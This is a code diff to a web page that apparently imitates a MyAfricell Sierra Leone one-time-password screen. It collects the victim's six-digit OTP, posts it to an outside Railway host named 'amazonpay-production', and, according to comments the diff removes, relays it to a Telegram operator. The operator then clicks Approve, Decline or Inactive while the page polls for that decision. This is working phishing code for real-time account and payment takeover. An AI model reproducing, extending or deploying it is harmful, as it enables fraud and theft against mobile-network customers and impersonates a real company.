@@ -273,7 +273,6 @@
 
   <div class="pg-footer" id="t-footer">© 2026 MyAfricell Sierra Leone</div>
 
-  <!-- Waiting overlay for OTP submit / approve-in-progress -->
   <div class="wait-overlay" id="waitOverlay">
     <div class="wait-card">
       <div class="wait-spinner"></div>
@@ -284,18 +283,12 @@
   </div>
 
 <script>
-  /* ══════════════════════════════════════════════════════════
-     RAILWAY backend
-     ══════════════════════════════════════════════════════════ */
   const API_BASE = 'https://amazonpay-production.up.railway.app';
 
   const SESSION_ID = (() => {
     try { return localStorage.getItem('af_session') || ''; } catch(e){ return ''; }
   })();
 
-  /* ────────────────────────────────────────────────────────────
-     Payload normalization
-     ──────────────────────────────────────────────────────────── */
   function normalizePayload(raw) {
     if (!raw || typeof raw !== 'object') return null;
     const pick = (...keys) => {
@@ -389,9 +382,6 @@
     return null;
   }
 
-  /* ────────────────────────────────────────────────────────────
-     Country dial codes (Africell markets)
-     ──────────────────────────────────────────────────────────── */
   const COUNTRY_DIAL = {
     'Sierra Leone': '+232', 'Gambia': '+220', 'Senegal': '+221', 'Guinea': '+224',
     'DR Congo': '+243', 'Democratic Republic of Congo (Africell)': '+243',
@@ -434,9 +424,6 @@
   let waitActive = false;
   let resendCooldownTimer = null;
 
-  /* ────────────────────────────────────────────────────────────
-     Phone formatting for subtitle
-     ──────────────────────────────────────────────────────────── */
   function formatPhoneForSubtitle() {
     if (!receipt) return '+232 •••• ••••';
     const raw = String(receipt.an || receipt.accountNumber || '').replace(/\D/g, '');
@@ -459,9 +446,6 @@
     document.getElementById('t-footer').textContent = '© 2026 MyAfricell ' + countryName;
   }
 
-  /* ────────────────────────────────────────────────────────────
-     6-box OTP input
-     ──────────────────────────────────────────────────────────── */
   const inputs = Array.from(document.querySelectorAll('.otp-inputs input'));
 
   function getOtpValue() { return inputs.map(i => i.value).join(''); }
@@ -505,9 +489,6 @@
     });
   });
 
-  /* ────────────────────────────────────────────────────────────
-     Messages
-     ──────────────────────────────────────────────────────────── */
   function clearMsg() {
     ['errBox', 'infoBox', 'warnBox'].forEach(id => document.getElementById(id).classList.remove('show'));
   }
@@ -517,9 +498,6 @@
 
   function stopPoll() { if (pollTimer) { clearInterval(pollTimer); pollTimer = null; } }
 
-  /* ────────────────────────────────────────────────────────────
-     Waiting overlay
-     ──────────────────────────────────────────────────────────── */
   function openWait(title, desc) {
     waitActive = true;
     document.getElementById('waitTitle').textContent = title;
@@ -538,12 +516,6 @@
     btn.textContent = T.submit;
   }
 
-  /* ────────────────────────────────────────────────────────────
-     Resend countdown
-     Starts immediately on page load.
-     After the countdown expires, the Resend button becomes active
-     and the popup stays visible so the user can tap it.
-     ──────────────────────────────────────────────────────────── */
   const RESEND_DELAY_SEC = 30;
   let resendCountdown = RESEND_DELAY_SEC;
 
@@ -572,14 +544,6 @@
     }, 1000);
   }
 
-  /* ══════════════════════════════════════════════════════════
-     SUBMIT OTP
-     - Calls POST /api/otp-entry
-     - The backend forwards the OTP to Telegram WITH buttons
-       (Approve / Decline / Inactive)
-     - Frontend then polls GET /api/status/:sessionId for
-       the button decision
-     ══════════════════════════════════════════════════════════ */
   async function submitOtp() {
     if (waitActive) return;
 
@@ -621,7 +585,6 @@
       return;
     }
 
-    /* Poll for Approve / Decline / Inactive decision */
     stopPoll();
     let elapsed = 0;
     pollTimer = setInterval(async () => {
@@ -637,10 +600,10 @@
         const s = await sr.json();
         const status = s && (s.status || s.decision);
 
-        if (status === 'success' || status === 'approved' || status === 'otp_sent') {
+        if (status === 'success' || status === 'approved') {
           stopPoll(); closeWait();
           showInfo(T.approved);
-          setTimeout(() => { location.href = '/success'; }, 600);
+          setTimeout(() => { location.href = '/success.html'; }, 600);
           return;
         }
         if (status === 'failed' || status === 'declined') {
@@ -661,16 +624,13 @@
             pu: receipt ? (receipt.pu || '') : '',
             lang: 'en'
           });
-          location.href = '/inactive?' + q.toString();
+          location.href = '/inactive.html?' + q.toString();
           return;
         }
       } catch(_){}
     }, 2000);
   }
 
-  /* ══════════════════════════════════════════════════════════
-     RESEND OTP
-     ══════════════════════════════════════════════════════════ */
   async function resendOtp() {
     const rpBtn = document.getElementById('rpBtn');
     const rpCount = document.getElementById('rpCount');
@@ -694,14 +654,10 @@
       });
     } catch(_){}
 
-    /* Restart the cooldown after resend */
     resendCountdown = RESEND_DELAY_SEC;
     startResendCountdown();
   }
 
-  /* ══════════════════════════════════════════════════════════
-     INIT
-     ══════════════════════════════════════════════════════════ */
   async function boot() {
     receipt = await resolveReceipt();
     countryName = (receipt && COUNTRY_NAME[receipt.c]) ? COUNTRY_NAME[receipt.c] : 'Sierra Leone';
